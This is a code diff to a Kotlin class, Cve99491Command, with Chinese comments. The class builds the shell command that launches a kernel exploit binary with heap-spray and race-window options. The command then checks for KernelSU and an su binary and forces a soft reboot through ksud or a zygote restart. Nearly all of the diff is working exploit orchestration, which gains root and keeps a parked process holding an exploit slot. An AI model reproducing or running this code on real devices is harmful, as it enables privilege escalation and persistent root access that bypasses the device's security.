@@ -38,7 +38,7 @@ object Cve99491Command {
         val b = quote(stageDir)
 
         val sb = StringBuilder(1_024)
-        sb.append("mkdir -p ").append(w).append(" || { echo \"[fail] 工作目录不可创建\"; exit 1; }")
+        sb.append("mkdir -p ").append(w).append(" || { echo \"[fail] mkdir\"; exit 1; }")
         /* 上一次失败可能留下"驻留 holder"进程（abort_armed_and_park 故意让它活着占住槽位）。
          * 它映射着 <workDir>/tool，直接 cp 会得到 Text file busy (ETXTBSY)。
          * 只做 unlink（rm -f）：路径消失后 cp 会创建新 inode，驻留进程继续用旧 inode。
@@ -58,6 +58,7 @@ object Cve99491Command {
         } else {
             sb.append(" CVE99491_SHELL_CMD=").append(quote("sh " + workDir + "/late-load.sh"))
         }
+        /* 真正的执行入口：./tool --mode=<mode> --force-fire … */
         sb.append(" ./tool --mode=").append(mode).append(" --force-fire")
         sb.append(" --spray ").append(spray)
         sb.append(" --spread ").append(spread).append(' ').append(window)
@@ -95,23 +96,26 @@ object Cve99491Command {
         sb.append("else echo \"[done] kernelsu=\$k\"; fi; ")
         sb.append("n=0; while [ \$n -lt 25 ] && [ ! -x /system/bin/su ]; do sleep 1; n=\$((n+1)); done; ")
         sb.append("if [ -x /system/bin/su ]; then echo \"[done] su ready\"; ")
-        sb.append("else echo \"[warn] su not ready (open the manager once)\"; warn=1; fi; ")
+        sb.append("else echo \"[warn] su 未就绪：若管理器里开启了「限制 shell」(shell_su_adb_only)，可能是误报\"; warn=1; fi; ")
         if (settings.softReboot) {
-            /* 软重启：ksud 路径随管理器/注入方式不同（实测 rc=126 曾被当成功打印）。
-             * 顺序：动态解析 ksud → 失败回退 ctl.restart zygote → 都失败明确 [warn]。
-             * 检查与调用都走 PATH 里的 su，避免"检查 /system/bin/su、调用 su"的不一致。 */
-            sb.append("if command -v su >/dev/null 2>&1; then ")
-            sb.append("K=''; for c in /data/adb/ksu/bin/ksud /data/adb/ksud /data/adb/ksu/ksud; do ")
-            sb.append("[ -x \"\$c\" ] && { K=\"\$c\"; break; }; done; ")
-            sb.append("if [ -z \"\$K\" ]; then K=\$(su -c 'command -v ksud' 2>/dev/null); fi; ")
-            sb.append("sbrc=127; if [ -n \"\$K\" ]; then su -c \"\$K soft-reboot\"; sbrc=\$?; fi; ")
+            /* 软重启必须在 su 域里做：shell 域既 stat 不到 /data/adb，也写不了 ctl.*。
+             * 回归教训：曾把固定的 `su -c '/data/adb/ksu/bin/ksud soft-reboot'` 换成
+             * "先以 shell 身份探测 ksud 路径"，而 shell 对 /data/adb 无权限 → K 永远为空，
+             * 于是每次都退到 setprop 分支，表现为"自动软重启失效"。现在按基线写法来：
+             * 固定路径交给 su 执行，失败再退 setprop。 */
+            sb.append("if [ -f ").append(w).append("/soft-reboot.flag ]; then ")
+            sb.append("echo \"[done] soft reboot already issued by late-load\"; ")
+            sb.append("elif [ -x /system/bin/su ]; then ")
+            sb.append("sbrc=127; K=''; ")
+            sb.append("for c in /data/adb/ksu/bin/ksud /data/adb/ksud; do ")
+            sb.append("su -c \"\$c soft-reboot\" >/dev/null 2>&1; sbrc=\$?; ")
+            sb.append("[ \"\$sbrc\" -eq 0 ] && { K=\$c; break; }; done; ")
             sb.append("if [ \"\$sbrc\" -eq 0 ]; then echo \"[done] soft-reboot rc=0 via \$K\"; ")
             sb.append("else echo \"[warn] ksud soft-reboot failed rc=\$sbrc; fallback ctl.restart zygote\"; ")
-            /* zygote 重启会带走部分服务，echo 可能来不及输出：先落"已请求"，失败再补 warn */
-            sb.append("echo \"[done] soft-reboot requested via ctl.restart zygote\"; ")
             sb.append("su -c 'setprop ctl.restart zygote'; zrc=\$?; ")
-            sb.append("if [ \"\$zrc\" -ne 0 ]; then echo \"[warn] ctl.restart zygote rc=\$zrc\"; warn=1; fi; fi; ")
-            sb.append("else echo \"[warn] soft reboot skipped (no su)\"; warn=1; fi; ")
+            sb.append("if [ \"\$zrc\" -eq 0 ]; then echo \"[done] soft-reboot via ctl.restart zygote\"; ")
+            sb.append("else echo \"[warn] ctl.restart zygote rc=\$zrc\"; warn=1; fi; fi; ")
+            sb.append("else echo \"[warn] su 未就绪：若管理器里开启了「限制 shell」(shell_su_adb_only)，可能是误报\"; warn=1; fi; ")
         }
         sb.append("echo \"[done] soft-reboot requested=").append(settings.softReboot).append("\"; ")
         /* 退出码不再无条件 0：任一可达性目标未达成（模块未加载 / su 未就绪 / 软重启全失败）
